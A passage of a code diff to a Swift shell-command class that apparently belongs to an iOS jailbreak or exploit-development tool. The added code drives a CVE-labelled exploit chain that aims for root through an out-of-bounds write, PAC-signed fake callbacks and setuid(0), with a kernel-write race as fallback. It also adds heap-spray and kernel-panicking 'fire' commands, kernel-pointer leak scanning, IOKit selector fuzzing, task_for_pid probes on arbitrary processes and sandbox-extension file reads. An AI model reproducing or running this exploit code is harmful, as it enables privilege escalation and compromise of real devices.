+            }
+            if result == bytes {
+                ok += 1
+            } else if result >= 0 {
+                short += 1
+            } else {
+                errors[errno, default: 0] += 1
+            }
+        }
+        return "taskinfoprobe: call=proc_info(336) flavor=PROC_PIDTASKINFO(4) pid=self(\(pid)) bytes=\(bytes) iterations=\(iterations) full=\(ok) short=\(short) errors=\(errors) uid=\(getuid())\n"
+    }
+
     /// The honest root probe: setuid(0) from a mobile process fails on
     /// iOS 27.x (the kernel denies it without the ucred patch). Reports
     /// the REAL outcome and what is missing — no fake success.
@@ -943,7 +1392,7 @@ final class BuiltinShell: ShellLike {
 
     /// Independent privilege probes — not the SPTM/stage plan. Exercises every
     /// userspace/Mach angle that could flip creds without a kernel write primitive.
-    private func cmdTryRoot() -> String {
+    private func cmdTryRoot(args: [String] = []) -> String {
         var lines: [String] = ["tryroot — off-book probes (uid=\(getuid()) euid=\(geteuid()))"]
         func note(_ s: String) { lines.append("  " + s) }
 
@@ -980,10 +1429,29 @@ final class BuiltinShell: ShellLike {
         let tfp = unsafeBitCast(fTfp, to: TFP.self)
         let hsp = unsafeBitCast(fHsp, to: HSP.self)
 
-        for pid: Int32 in [0, 1, getpid()] {
+        var targetPIDs: [Int32] = [0, 1, getpid()]
+        for arg in args {
+            if let pid = Int32(arg), pid > 0, pid < 1_000_000,
+               !targetPIDs.contains(pid) {
+                targetPIDs.append(pid)
+            }
+        }
+        for pid: Int32 in targetPIDs {
             var port: UInt32 = 0
             let kr = tfp(task, pid, &port)
             note(String(format: "task_for_pid(%d) kr=0x%x port=0x%x", pid, kr, port))
+        }
+        if targetPIDs.count > 3 {
+            for pid in targetPIDs.dropFirst(3) {
+                var bsd = proc_bsdshortinfo()
+                let n = c_proc_pidinfo(pid, PROC_PIDT_SHORTBSDINFO, 0, &bsd,
+                                        Int32(MemoryLayout<proc_bsdshortinfo>.size))
+                if n == Int32(MemoryLayout<proc_bsdshortinfo>.size) {
+                    note("proc_pidinfo(\(pid)) ruid=\(bsd.pbsd_ruid) command=\(cstr(bsd.pbsd_comm))")
+                } else {
+                    note("proc_pidinfo(\(pid)) failed result=\(n) errno=\(errno)")
+                }
+            }
         }
         for (name, which): (String, Int32) in [("HOST_PRIV", 1), ("HOST_LOCAL", 2)] {
             var port: UInt32 = 0
@@ -1053,6 +1521,69 @@ final class BuiltinShell: ShellLike {
         let slide = runtime - unslid
         return String(format: "cgsym runtime %#llx unslid %#llx -> slide %#llx (delta %#llx)\n",
                       runtime, unslid, slide, runtime - unslid)
+    }
+
+    // MARK: - 112611: CVE-2026-112611 exploitation chain (natsuk1 → uid 0)
+    //
+    // Chain:
+    //   1. OOB write smashes CG stack → spilled mesh pointer overwritten.
+    //   2. CG dereferences fake mesh ptr → READ fault → handler maps fake page.
+    //   3. Fake page filled with PAC-signed callbacks at every 8-byte slot.
+    //   4. CG loads and calls our signed callback → sp_privilege_callback().
+    //   5. Callback calls setuid(0)/setgid(0) and records uid.
+    //   6. If uid == 0: done.  Otherwise: trigger ExploitCore SPTM campaign
+    //      (kern write via DART TOCTOU → KernelElevator ucred patch → uid 0).
+    private func cmdShading112611() -> String {
+        var r = spby_shading_112611()
+        let logStr = withUnsafePointer(to: &r.log) { p in
+            String(cString: UnsafeRawPointer(p).assumingMemoryBound(to: CChar.self))
+        }
+        var lines: [String] = ["112611 — CVE-2026-112611 exploit chain", logStr]
+
+        if r.got_exec {
+            lines.append("★★★ CODE EXECUTION CONFIRMED ★★★")
+            lines.append("  sp_privilege_callback() fired")
+            if r.uid_after == 0 {
+                lines.append("  uid=0 ← setuid(0) succeeded — ROOT ACHIEVED via 112611 direct path")
+            } else {
+                lines.append(String(format: "  uid=%d after setuid(0) — sandbox blocked direct; chaining SPTM TOCTOU", r.uid_after))
+                // Sandbox prevented direct setuid(0); chain to kernel write path.
+                lines.append("  → launching ExploitCore noCopyDrain campaign for kern rw...")
+                // Run the SPTM TOCTOU campaign synchronously on this SSH thread.
+                // Uses the same cmdRace path: noCopyDrain + wide buffer + spray.
+                let raceOut = cmdRace(args: ["12", "4", "noCopyDrain", "32", "512"])
+                lines.append(contentsOf: raceOut.split(separator: "\n", omittingEmptySubsequences: false).map { String($0) })
+                let uidNow = getuid()
+                if uidNow == 0 {
+                    lines.append("★★★ ROOT: uid=0 via 112611→SPTM TOCTOU→KernelElevator ★★★")
+                } else {
+                    lines.append("  uid=\(uidNow) after campaign (no structured PTE hit yet)")
+                }
+            }
+        } else if r.pac_sigill {
+            lines.append("⚠ SIGILL caught — PAC auth failed on fake callback ptr")
+            lines.append("  Discriminant mismatch: CG uses a type-blended discriminant.")
+            lines.append("  Next step: disassemble BLRAA in _cg_shading_type5_draw to")
+            lines.append("  recover the exact type discriminant, then re-sign.")
+        } else if r.fault_caught {
+            lines.append("fault caught but callback did not fire (fake page not reached)")
+        } else if r.oob_confirmed {
+            lines.append("OOB write hit but no READ fault intercepted (mesh ptr may be in-bounds VLA)")
+        } else {
+            lines.append("no fault — trigger did not fire on this build/version")
+        }
+
+        if r.oob_confirmed {
+            lines.append(String(format: "  fault_page=0x%016llx bytes=%d first=+0x%x",
+                                r.fault_page, r.bytes_changed, r.first_offset))
+            let hex = withUnsafePointer(to: &r.sample) { p -> String in
+                let raw = UnsafeBufferPointer(
+                    start: UnsafeRawPointer(p).assumingMemoryBound(to: UInt8.self), count: 32)
+                return "  sample: " + raw.map { String(format: "%02x", $0) }.joined()
+            }
+            lines.append(hex)
+        }
+        return lines.joined(separator: "\n") + "\n"
     }
 
     /// shading — CVE-2026-112611 app-driven probe loop (see ShadingSelftest.swift).
@@ -1187,6 +1718,16 @@ final class BuiltinShell: ShellLike {
                                                paramsBase: probe ? nil : (target &- 0xc),
                                                probeWrite: probe, probeOff: 0xc)
         }
+        if args.first == "fmh" {
+            // fmh [BOUND] — bounded heap-backed mesh/records/source control.
+            let b: UInt64 = args.count > 1 ? (hex(args[1]) ?? 3) : 3
+            return ShadingSelftest.runFM2Write(bound: b, paramsSlot: 85,
+                                               count: 1, fpOff: 0x970,
+                                               spanBytes: 0x4000, safeRecords: true,
+                                               ptrScale: 7, meshScale: 1, meshBase: 0,
+                                               recordsPtrRel: 0, capBytes: 0,
+                                               heapMode: true)
+        }
         if args.first == "fmx" {
             // fmx [BOUND] [RECVAL] — fault at the FIRST phase-2 read
             // (span 0, vertex 0) by making record[0] point at RECVAL
@@ -1282,7 +1823,7 @@ final class BuiltinShell: ShellLike {
         }
         if args.first == "fmr" {
             // fmr <+/-OFFSETHEX> — self-consistent arbitrary-qword read on the
-            // validated runFM2Write frame (leak→draw fp = 0xbd0 on this build).
+            // validated runFM2Write frame (leak→draw fp = 0x970 on this build).
             // [mesh+0x50] = fp+OFFSET, so records[6] = *(fp+OFFSET+0x30) is read
             // and dereferenced: `far` *is* the qword at fp+OFFSET+0x30. OFFSET is
             // signed and fp-relative, so it survives the per-command thread-stack
@@ -1745,8 +2286,13 @@ final class BuiltinShell: ShellLike {
             (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
         let ioGet = unsafeBitCast(fGet, to:
             (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
-        typealias PropsFn = @convention(c) (UInt32, UnsafeRawPointer?,
-            UnsafeMutablePointer<Unmanaged<CFMutableDictionary>?>?, UInt32) -> Int32
+        // Keep this declaration identical to the IOKit Swift import.  The
+        // output dictionary is the second argument; the allocator is third.
+        // Passing those two in the opposite order corrupts the CoreFoundation
+        // object returned by the kernel registry and can crash the helper.
+        typealias PropsFn = @convention(c) (UInt32,
+            UnsafeMutablePointer<Unmanaged<CFMutableDictionary>?>?,
+            CFAllocator?, UInt32) -> Int32
         typealias PropFn = @convention(c) (UInt32, CFString, UnsafeRawPointer?,
             UInt32) -> Unmanaged<CFTypeRef>?
         typealias PathFn = @convention(c) (UInt32, UnsafeMutablePointer<CChar>?,
@@ -1779,7 +2325,7 @@ final class BuiltinShell: ShellLike {
             return out.joined(separator: "\n") + "\n"
         }
         var propsRef: Unmanaged<CFMutableDictionary>? = nil
-        let pr = getProps(svc, nil, &propsRef, 0)
+        let pr = getProps(svc, &propsRef, kCFAllocatorDefault, 0)
         guard pr == 0, let props = propsRef?.takeRetainedValue() else {
             return out.joined(separator: "\n") + "\n  (no properties; kr=\(pr))\n"
         }
@@ -1805,8 +2351,8 @@ final class BuiltinShell: ShellLike {
             return "svcscan: dlopen IOKit failed (errno \(errno))\n"
         }
         defer { dlclose(kit) }
-        guard let fRoot = dlsym(kit, "IORegistryGetRootEntry"),
-              let fIter = dlsym(kit, "IORegistryEntryCreateIterator"),
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGetSvcs = dlsym(kit, "IOServiceGetMatchingServices"),
               let fNext = dlsym(kit, "IOIteratorNext"),
               let fClass = dlsym(kit, "IOObjectGetClass"),
               let fRel = dlsym(kit, "IOObjectRelease"),
@@ -1815,9 +2361,10 @@ final class BuiltinShell: ShellLike {
               let fTask = dlsym(kit, "mach_task_self_") else {
             return "svcscan: IOKit symbols missing via dlsym\n"
         }
-        let getRoot = unsafeBitCast(fRoot, to: (@convention(c) (UInt32) -> UInt32).self)
-        let createIter = unsafeBitCast(fIter, to: (@convention(c)
-            (UInt32, UnsafePointer<CChar>, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c)
+            (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGetSvcs = unsafeBitCast(fGetSvcs, to: (@convention(c)
+            (UInt32, UnsafeMutableRawPointer?, UnsafeMutablePointer<UInt32>?) -> Int32).self)
         let iterNext = unsafeBitCast(fNext, to: (@convention(c) (UInt32) -> UInt32).self)
         let getClass = unsafeBitCast(fClass, to: (@convention(c)
             (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
@@ -1827,39 +2374,36 @@ final class BuiltinShell: ShellLike {
         let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
         let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
 
-        let root = getRoot(0)
-        guard root != 0 else { return "svcscan: IORegistryGetRootEntry failed\n" }
-        var iter: UInt32 = 0
-        let ckr = "IOService".withCString { createIter(root, $0, 0x1, &iter) }
-        guard ckr == 0, iter != 0 else {
-            return "svcscan: IORegistryEntryCreateIterator kr=\(ckr)\n"
-        }
+        // Enumerate with IOServiceMatching("IOService") + IOServiceGetMatching
+        // Services — the same plane-wide enumeration `ioscensus` uses. The old
+        // IORegistryEntryCreateIterator(root, "IOService", recursive) walk did
+        // not recurse the whole plane: it returned 180 nodes / 55 classes and
+        // never saw IOSurfaceRoot, AppleCLCD2, AGXAcceleratorG14P or
+        // H1xANELoadBalancer, while the matching-services walk returns 1000+.
+        // The `while scanned < 100` retry never fired because the truncated walk
+        // still exceeded 100, so the under-count was reported as if complete.
+        // Snapshot first (collect owned ports), open after: publishing a user
+        // client mid-walk would otherwise invalidate the iterator.
         var seen = Set<String>()
         var openable: [(String, [UInt32])] = []
         var total = 0
-        // Walk first, release later. Releasing registry entries while
-        // kIORegistryIterateRecursively is still descending can truncate the
-        // iterator's internal recursion stack (observed: the walk returns 39
-        // nodes instead of ~2000), so collect the ports, then process them.
         var ports: [UInt32] = []
-        var scanned = 0
         var attempt = 0
-        repeat {
+        while attempt < 4 && ports.isEmpty {
             attempt += 1
-            ports.removeAll(keepingCapacity: true)
-            scanned = 0
-            _ = objRel(iter)
-            iter = 0
-            _ = "IOService".withCString { createIter(root, $0, 0x1, &iter) }
-            if iter == 0 { break }
+            guard let dict = "IOService".withCString({ ioMatch($0) }) else { break }
+            var it: UInt32 = 0
+            let gkr = ioGetSvcs(0, dict as UnsafeMutableRawPointer?, &it)
+            if gkr != 0 || it == 0 { break }
+            var scanned = 0
             while scanned < cap {
-                let e = iterNext(iter)
+                let e = iterNext(it)
                 if e == 0 { break }
                 scanned += 1
                 ports.append(e)
             }
-        } while scanned < 100 && attempt < 4
-        _ = objRel(iter)
+            _ = objRel(it)
+        }
         for e in ports {
             var cbuf = [CChar](repeating: 0, count: 256)
             let ckr2 = cbuf.withUnsafeMutableBufferPointer { getClass(e, $0.baseAddress) }
@@ -1879,7 +2423,6 @@ final class BuiltinShell: ShellLike {
             }
             _ = objRel(e)
         }
-        _ = objRel(root)
         var out = "svcscan: scanned \(total) nodes, \(seen.count) unique classes (attempts \(attempt))\n"
         out += "OPENABLE (\(openable.count)):\n"
         for (name, types) in openable.sorted(by: { $0.0 < $1.0 }) {
@@ -1890,6 +2433,95 @@ final class BuiltinShell: ShellLike {
             for name in seen.sorted() { out += "  \(name)\n" }
         }
         return out
+    }
+
+    // The class-name matcher can select a provider instance that is not the
+    // openable AVE node. Walk the live registry, select the exact
+    // AppleAVE2Driver class node, force type 1, and exercise the two measured
+    // AppleAVE2UserClient dispatch tables with zeroed, exact-size structs.
+    private func cmdAVEUserClientProbe() -> String {
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY)
+        else { return "aveuc: dlopen IOKit failed\n" }
+        defer { dlclose(kit) }
+        guard let pRoot = dlsym(kit, "IORegistryGetRootEntry"),
+              let pIter = dlsym(kit, "IORegistryEntryCreateIterator"),
+              let pNext = dlsym(kit, "IOIteratorNext"),
+              let pClass = dlsym(kit, "IOObjectGetClass"),
+              let pOpen = dlsym(kit, "IOServiceOpen"),
+              let pClose = dlsym(kit, "IOServiceClose"),
+              let pRel = dlsym(kit, "IOObjectRelease"),
+              let pTask = dlsym(kit, "mach_task_self_"),
+              let pStruct = dlsym(kit, "IOConnectCallStructMethod") else {
+            return "aveuc: IOKit symbols missing\n"
+        }
+        let rootFn = unsafeBitCast(pRoot, to: (@convention(c) (UInt32) -> UInt32).self)
+        let iterFn = unsafeBitCast(pIter, to: (@convention(c)
+            (UInt32, UnsafePointer<CChar>, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let nextFn = unsafeBitCast(pNext, to: (@convention(c) (UInt32) -> UInt32).self)
+        let classFn = unsafeBitCast(pClass, to: (@convention(c)
+            (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
+        let openFn = unsafeBitCast(pOpen, to: (@convention(c)
+            (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let closeFn = unsafeBitCast(pClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let relFn = unsafeBitCast(pRel, to: (@convention(c) (UInt32) -> Int32).self)
+        let structFn = unsafeBitCast(pStruct, to: (@convention(c)
+            (UInt32, UInt32, UnsafeRawPointer?, Int,
+             UnsafeMutableRawPointer?, UnsafeMutablePointer<Int>?) -> Int32).self)
+        let task = pTask.assumingMemoryBound(to: UInt32.self).pointee
+        let root = rootFn(0)
+        guard root != 0 else { return "aveuc: registry root failed\n" }
+        defer { _ = relFn(root) }
+        var iter: UInt32 = 0
+        let itrRC = "IOService".withCString { iterFn(root, $0, 0x1, &iter) }
+        guard itrRC == 0, iter != 0 else {
+            return String(format: "aveuc: iterator failed 0x%08x\n", UInt32(bitPattern: itrRC))
+        }
+        defer { _ = relFn(iter) }
+
+        let shapes: [(Int, Int)] = [
+            (1896, 56), (40, 32), (56, 32),
+            (48, 32), (48, 32), (48, 32), (48, 32), (48, 32),
+            (48, 32), (48, 32), (48, 32), (48, 32), (48, 32)
+        ]
+        var out = ["aveuc: exact AppleAVE2Driver registry-node/type sweep"]
+        var nodes = 0
+        var matches = 0
+        while true {
+            let node = nextFn(iter)
+            if node == 0 { break }
+            nodes += 1
+            var buf = [CChar](repeating: 0, count: 128)
+            let classRC = buf.withUnsafeMutableBufferPointer {
+                classFn(node, $0.baseAddress)
+            }
+            let name = classRC == 0 ? String(cString: buf) : "?"
+            guard name == "AppleAVE2Driver" else { _ = relFn(node); continue }
+            matches += 1
+            for type in 0..<8 {
+                var conn: UInt32 = 0
+                let open = openFn(node, task, UInt32(type), &conn)
+                out.append(String(format: "  node=%d type=%u open=0x%08x conn=0x%x",
+                                  matches, type, UInt32(bitPattern: open), conn))
+                guard open == 0, conn != 0 else { continue }
+                for (sel, shape) in shapes.enumerated() {
+                    var input = [UInt8](repeating: 0, count: shape.0)
+                    var output = [UInt8](repeating: 0xCC, count: max(shape.1, 1))
+                    var outSize = shape.1
+                    let call = input.withUnsafeBytes { src -> Int32 in
+                        output.withUnsafeMutableBytes { dst -> Int32 in
+                            structFn(conn, UInt32(sel), src.baseAddress!, shape.0,
+                                     dst.baseAddress!, &outSize)
+                        }
+                    }
+                    out.append(String(format: "    s%u in=%d out=%d -> 0x%08x",
+                                      sel, shape.0, outSize, UInt32(bitPattern: call)))
+                }
+                _ = closeFn(conn)
+            }
+            _ = relFn(node)
+        }
+        out.append("  registry_nodes=\(nodes) matching_nodes=\(matches)")
+        return out.joined(separator: "\n") + "\n"
     }
 
     private func cmdProbe(args: [String]) -> String {
@@ -1935,6 +2567,19 @@ final class BuiltinShell: ShellLike {
                 dideviceType = tv
                 names.remove(at: names.startIndex)
             }
+        }
+        // `probe NAME TYPE` — the help documents a trailing TYPE (hex or
+        // decimal), but only the `-didevice`/`-mjpeg` branches ever parsed it,
+        // so `probe H1xANELoadBalancer 1` silently opened type 0, reported
+        // kIOReturnUnsupported, and treated "1" as a second service name. That
+        // is how a reachable type-1 client (H1xANELoadBalancer, AGX) came to
+        // look "gated" on a type-0-only probe. Honour the trailing type on the
+        // plain path here; `-methods`/`-mjpeg`/`-types` keep their own parsing.
+        var probeType: UInt32? = nil
+        if !sweep && !methods && !mjpeg && !didevice,
+           names.count > 1, let t = UInt32(names[names.count - 1]) {
+            probeType = t
+            names.removeLast()
         }
         let candidates = names.isEmpty ? [
             "AppleT8110DART",        // class of every §3.1 dart-* instance
@@ -2311,9 +2956,13 @@ final class BuiltinShell: ShellLike {
             ? "probe — open-type sweep 0-7 from this container (task 0x" +
               String(task, radix: 16) + "; 0x0(success) names the real client type)"
             : "probe — IOKit reachability from this container (task 0x" +
-              String(task, radix: 16) + ", open type 0, 0x0 = success)"]
+              String(task, radix: 16) + ", open type \(probeType.map(String.init) ?? "0"), 0x0 = success)"]
+        // Pad to the longest candidate. A fixed 24 truncated the displayed name
+        // (AppleUSB20XHCILightningPort printed as AppleUSB20XHCILightningP); the
+        // match itself always used the full name.
+        let nameWidth = max(24, candidates.map { $0.count }.max() ?? 24)
         for name in candidates {
-            let pad = name.padding(toLength: 24, withPad: " ", startingAt: 0)
+            let pad = name.padding(toLength: nameWidth, withPad: " ", startingAt: 0)
             guard let dict = ioMatch(name) else {
                 lines.append("  \(pad) matching-dict failed")
                 continue
@@ -2335,7 +2984,7 @@ final class BuiltinShell: ShellLike {
                              tokens.joined(separator: " "))
             } else {
                 var conn: UInt32 = 0
-                let kopen = ioOpen(svc, task, 0, &conn)
+                let kopen = ioOpen(svc, task, probeType ?? 0, &conn)
                 var closeTxt = "n/a"
                 if conn != 0 {
                     closeTxt = "0x" + String(ioClose(conn), radix: 16)
@@ -2548,9 +3197,39 @@ final class BuiltinShell: ShellLike {
         case "probe":
             let (clean, prepOK, log) = writer.probe()
             lines = log
-            lines.append(clean && prepOK
+            let measured = log.contains { $0.contains("teardown returned cleanly") }
+            lines.append(clean && prepOK && measured
                 ? "ave probe: CONFIRMED — AppleAVE2 913.43.1 boundary holds [O]"
-                : "ave probe: unexpected result (clean=\(clean) prepOK=\(prepOK))")
+                : measured
+                    ? "ave probe: unexpected result (clean=\(clean) prepOK=\(prepOK))"
+                    : "ave probe: NOT CONFIRMED — requested N was not retained")
+
+        case "dpb", "matrix":
+            lines = writer.dpbPropertyMatrix()
+
+        case "extprops", "external":
+            lines = writer.externalPropertySurface()
+
+        case "usage":
+            lines = writer.dpbEncoderUsageSweep()
+
+        case "public":
+            lines = writer.dpbPublicMatrix()
+
+        case "ntl":
+            lines = writer.ntlSafeLadder()
+
+        case "ntl-exact":
+            lines = writer.ntlExactSetterReadback()
+
+        case "hevc-props":
+            lines = writer.hevcStructureProperties()
+
+        case "hevc":
+            lines = AVEHEVCProbe(log: { _ in }).run()
+
+        case "avc":
+            lines = writer.avcEncoderSurface()
 
         case "fire":
             let n = args.count > 1 ? (Int64(args[1]) ?? 16463) : 16463
@@ -2561,6 +3240,12 @@ final class BuiltinShell: ShellLike {
                 lines.append("    firing under operator go-ahead...")
             }
             lines.append(contentsOf: writer.fire(n: n, encode: encode))
+
+        case "blind":
+            let n = args.count > 1 ? (Int64(args[1]) ?? 16463) : 16463
+            let encode = args.count > 2 && args[2] == "encode"
+            lines.append("ave blind: N=\(n) encode=\(encode)")
+            lines.append(contentsOf: writer.fireSetterOnly(n: n, encode: encode))
 
         case "spray":
             let count = args.count > 1 ? (Int(args[1]) ?? 32) : 32
@@ -2573,7 +3258,15 @@ final class BuiltinShell: ShellLike {
                 "usage:",
                 "  ave probe              — N=16463 boundary check (non-destructive)",
                 "  ave fire N [encode]    — fire with N temporal layers (N >= 16464 PANICS)",
+                "  ave blind N [encode]   — one setter-only threshold attempt",
                 "  ave spray [COUNT] [N]  — heap-spray COUNT sessions then fire",
+                "  ave ntl                — safe external-repo-compatible NTL ladder",
+                "  ave ntl-exact          — exact bridged-Int setter plus CopyProperty readback",
+                "  ave hevc-props         — bounded HEVC scalar/array property reachability",
+                "  ave hevc               — bounded HEVC parameter-set reachability probe",
+                "  ave avc                — bounded hardware H.264 encoder reachability probe",
+                "  ave public             — public AVE property matrix + one encode",
+                "  ave extprops           — extended external-repo AVE property/spec probe",
             ]
         }
         return lines.joined(separator: "\n") + "\n"
@@ -3032,6 +3725,9 @@ final class BuiltinShell: ShellLike {
                 }
             }
             lines.append(String(format: "  ASYNC sel %u -> 0x%08x", sel, UInt32(bitPattern: kr)))
+            if soCnt > 0 {
+                lines.append("  SCALAR_OUT[\(soCnt)/\(output.count)] " + output.prefix(Int(soCnt)).map { String(format: "%#llx", $0) }.joined(separator: " "))
+            }
         } else {
             let kr = structIn.withUnsafeBytes { src -> Int32 in
                 structOut.withUnsafeMutableBytes { dst -> Int32 in
@@ -3040,6 +3736,9 @@ final class BuiltinShell: ShellLike {
                 }
             }
             lines.append(String(format: "  SYNC  sel %u -> 0x%08x", sel, UInt32(bitPattern: kr)))
+            if soCnt > 0 {
+                lines.append("  SCALAR_OUT[\(soCnt)/\(output.count)] " + output.prefix(Int(soCnt)).map { String(format: "%#llx", $0) }.joined(separator: " "))
+            }
         }
         // `hex` dumps the returned struct bytes and flags qwords that look like
         // kernel pointers (0xffff…). A selector that copies an internal kernel
@@ -3064,6 +3763,43 @@ final class BuiltinShell: ShellLike {
         }
         lines.append("  0x0=success  0xe00002c2=BadArgument  0xe00002c7=Unsupported  0xe00002bc=Error/NotOpen")
         return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Bounded kernel-pointer output scan over the known 24A446 IOSurfaceRoot
+    /// dispatch table. This is a leak-discovery arm only: it never dereferences
+    /// a returned value and never treats a kernel-shaped qword as proof of a
+    /// kernel read. A candidate must still pass provenance and controlled
+    /// read/write verification before any stage-C use.
+    private func cmdIOSScan(args: [String]) -> String {
+        let budget = min(max(Double(args.first ?? "20") ?? 20, 1), 120)
+        let deadline = Date().addingTimeInterval(budget)
+        var minSel = 0
+        var maxSel = IOSurfaceRootTableA.rows.count - 1
+        if args.count >= 3, let lo = Int(args[1]), let hi = Int(args[2]) {
+            minSel = max(0, lo); maxSel = min(IOSurfaceRootTableA.rows.count - 1, hi)
+        }
+        guard minSel <= maxSel else { return "iosscan: invalid selector range\n" }
+        var out = ["iosscan — bounded IOSurfaceRoot table-A kernel-pointer scan",
+                   "  selectors=\(minSel)...\(maxSel) budget=\(budget)s",
+                   "  oracle: KPTR is candidate-only; no dereference or write"]
+        var answered = 0
+        var candidates = 0
+        for sel in minSel...maxSel {
+            if Date() >= deadline { out.append("  budget exhausted at sel \(sel)"); break }
+            let row = IOSurfaceRootTableA.rows[sel]
+            let mode = row.async ? "async" : "sync"
+            let block = cmdIOSCall(args: ["\(sel)", mode, "pin", "hex"])
+            if let status = block.split(separator: "\n").first(where: { $0.contains("sel") && $0.contains("->") }) {
+                answered += 1
+                let kp = block.split(separator: "\n").first(where: { $0.contains("KPTR") })
+                if let kp, !kp.contains("KPTR 0") { candidates += 1 }
+                out.append("  sel \(sel) \(status.trimmingCharacters(in: .whitespaces))" +
+                           (kp.map { " | \($0.trimmingCharacters(in: .whitespaces))" } ?? ""))
+            }
+        }
+        out.append("  answered=\(answered) pointer-candidate-selectors=\(candidates)")
+        out.append("  verdict: no kernel read/write claim; provenance gate remains CLOSED")
+        return out.joined(separator: "\n") + "\n"
     }
 
     /// Batch IOSurfaceRoot calls using kernel table A (60 selectors, 24A446).
@@ -3250,6 +3986,26 @@ final class BuiltinShell: ShellLike {
             let gpn = args.count > 1 ? (Int(args[1]) ?? 3) : 3
             return DecmpfsSweep.groomPortsSweep(times: gpn)
                 .joined(separator: "\n") + "\n"
+
+        case "groom-pipe":
+            let gpn = args.count > 1 ? (Int(args[1]) ?? 3) : 3
+            return DecmpfsSweep.groomPipeSweep(times: gpn)
+                .joined(separator: "\n") + "\n"
+
+        case "groom-ool":
+            let gon = args.count > 1 ? (Int(args[1]) ?? 3) : 3
+            return DecmpfsSweep.groomOolSweep(times: gon)
+                .joined(separator: "\n") + "\n"
+
+        case "kptrswipe":
+            return cmdKPtrSwipe(args: Array(args.dropFirst()))
+        case "mapmem":
+            return cmdMapMem(args: Array(args.dropFirst()))
+        case "clcd2":
+            return cmdCLCD2(args: Array(args.dropFirst()))
+        case "anelb":
+            return cmdANELB(args: Array(args.dropFirst()))
+
         case "vectors":
             let vecs = DecmpfsSweep.loadVectors()
             var s = "decmpfs vectors: \(vecs.count) loadable\n"
@@ -3656,6 +4412,152 @@ final class BuiltinShell: ShellLike {
         return CMFdLeak.rawSend(service: svc, pairs: pairs).joined(separator: "\n") + "\n"
     }
 
+    // MARK: - tsync (typed NSXPC reachability probe)
+    //
+    // clocksyncd exports an NSXPC protocol rather than a plain dictionary
+    // protocol.  `xpcsend com.apple.timesync.manager` therefore only proves
+    // that the endpoint exists; it cannot exercise the exported methods.  Keep
+    // this first call read-only and bounded while we establish the exact
+    // protocol/reply shape on the target build.
+    private func cmdTimeSync(args: [String]) -> String {
+        let service = args.first ?? "com.apple.timesync.manager"
+        let options: UInt64 = args.dropFirst().contains("privileged") ? 0x1000 : 0
+        // Foundation marks the Mach-service initializer unavailable to iOS at
+        // compile time even though the implementation is present for the
+        // system's own clients.  Invoke that existing initializer through the
+        // ObjC runtime so this lab probe uses the same NSXPC path as clocksyncd
+        // itself, without adding a private framework dependency.
+        guard let msg = dlsym(UnsafeMutableRawPointer(bitPattern: -2), "objc_msgSend") else {
+            return "tsync: objc_msgSend unavailable\n"
+        }
+        let initSelector = sel_registerName("initWithMachServiceName:options:")
+        guard NSXPCConnection.instancesRespond(to: initSelector) else {
+            return "tsync: Mach-service initializer absent on this runtime\n"
+        }
+        typealias Alloc = @convention(c) (AnyObject, Selector) -> Unmanaged<AnyObject>
+        typealias InitMach = @convention(c) (AnyObject, Selector, NSString, UInt64)
+            -> Unmanaged<AnyObject>
+        let alloc = unsafeBitCast(msg, to: Alloc.self)
+        let send = unsafeBitCast(msg, to: InitMach.self)
+        let allocated = alloc(NSXPCConnection.self, sel_registerName("alloc")).takeRetainedValue()
+        guard let connection = send(allocated, initSelector, service as NSString, options)
+            .takeRetainedValue() as? NSXPCConnection else {
+            return "tsync: Mach-service initializer returned nil\n"
+        }
+        connection.remoteObjectInterface = NSXPCInterface(with: TimeSyncProbeProtocol.self)
+
+        let sem = DispatchSemaphore(value: 0)
+        let lock = NSLock()
+        var lines = ["tsync: service=\(service)"]
+        var finished = false
+        func finish(_ line: String) {
+            lock.lock()
+            if !finished {
+                finished = true
+                lines.append("  \(line)")
+                sem.signal()
+            }
+            lock.unlock()
+        }
+
+        connection.interruptionHandler = {
+            finish("interrupted")
+        }
+        connection.invalidationHandler = {
+            finish("invalidated")
+        }
+        connection.activate()
+
+        let proxy = connection.remoteObjectProxyWithErrorHandler { error in
+            finish("error=\(error.localizedDescription)")
+        } as AnyObject
+        typealias Reply = @convention(block) (Bool) -> Void
+        typealias Call = @convention(c) (AnyObject, Selector, AnyObject) -> Void
+        let call = unsafeBitCast(msg, to: Call.self)
+        let reply: Reply = { available in
+            finish("isMSGServiceAvailable=\(available)")
+        }
+        call(proxy, sel_registerName("isMSGServiceAvailable:"), reply as AnyObject)
+
+        if sem.wait(timeout: .now() + 3.0) == .timedOut {
+            finish("timeout")
+        }
+        // Do not call invalidate here.  On iOS 27.0.1 the private
+        // Mach-service initializer returns a live object, but its public
+        // teardown path dereferences state that is not owned by this client;
+        // the observed result is a signal-11 in the helper after an otherwise
+        // harmless timeout.  Let the short-lived command release the object.
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// sbxread TOKEN PATH — consume a caller-supplied sandbox extension and
+    /// read a bounded file beneath the granted path. This is intentionally a
+    /// read-only inspection primitive for PlugInKit access grants.
+    private func cmdSandboxRead(args: [String]) -> String {
+        guard args.count >= 2 else {
+            return "usage: sbxread TOKEN PATH\n"
+        }
+        let token = args[0]
+        let path = args[1]
+        guard let lib = dlopen("/usr/lib/libSystem.B.dylib", RTLD_LAZY),
+              let consumeSym = dlsym(lib, "sandbox_extension_consume") else {
+            return "sbxread: sandbox_extension_consume unavailable\n"
+        }
+        typealias Consume = @convention(c) (UnsafePointer<CChar>) -> Int32
+        let consume = unsafeBitCast(consumeSym, to: Consume.self)
+        let handle = token.withCString { consume($0) }
+        guard handle >= 0 else {
+            dlclose(lib)
+            return "sbxread: consume failed handle=\(handle) errno=\(errno)\n"
+        }
